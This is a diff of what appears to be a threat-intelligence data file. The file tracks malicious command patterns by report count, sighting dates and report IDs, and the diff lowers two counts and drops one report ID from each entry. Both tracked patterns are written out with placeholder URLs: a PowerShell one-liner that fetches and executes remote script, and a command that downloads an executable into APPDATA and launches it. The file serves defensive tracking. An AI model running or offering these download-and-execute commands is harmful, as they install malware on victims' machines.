@@ -269,11 +269,10 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 45,
-    "FirstSeen": "2026-12-02T10:04:41.133000+00:00",
+    "ReportCount": 44,
+    "FirstSeen": "2026-12-02T15:03:21.081000+00:00",
     "LastSeen": "2026-12-08T11:12:02.428000+00:00",
     "ReportIds": [
-      "cmx5yls7v0ali0omloadflcrb",
       "cmx699vbc0ay90oml3g7qsnck",
       "cmx6a80qj0be40omluvbnozja",
       "cmx6pybg80da70omlovefww27",
@@ -342,11 +341,10 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 8,
-    "FirstSeen": "2026-12-02T10:04:29.026000+00:00",
+    "ReportCount": 7,
+    "FirstSeen": "2026-12-03T03:09:12.132000+00:00",
     "LastSeen": "2026-12-08T11:53:11.114000+00:00",
     "ReportIds": [
-      "cmx5ylitv0aky0oml56q440ks",
       "cmx6z7bhr0dnl0oml6ifg6cl5",
       "cmx7c5jcb0dzf0omloahs8wgk",
       "cmx7oxco30ejq0omle7mq08wh",
